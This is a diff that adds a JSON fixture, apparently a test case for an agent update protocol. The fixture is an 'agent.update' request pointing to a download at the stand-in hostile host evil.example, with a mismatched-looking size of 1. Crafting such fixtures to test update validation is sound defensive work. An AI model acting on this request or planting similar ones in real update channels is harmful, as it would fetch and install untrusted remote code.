@@ -1,0 +1,11 @@
+{
+  "type": "request",
+  "id": "6f1c2c1e-8a4b-4d2e-9c1a-3b5d7e9f0a12",
+  "method": "agent.update",
+  "params": {
+    "version": "2.0.1+def5678",
+    "url": "https://evil.example/agent",
+    "sha256": "3a7bd3e2360a3d29eea436fcfb7e44c735d117c42d1c1835420b6b9942dd4f1b",
+    "size": 1
+  }
+}
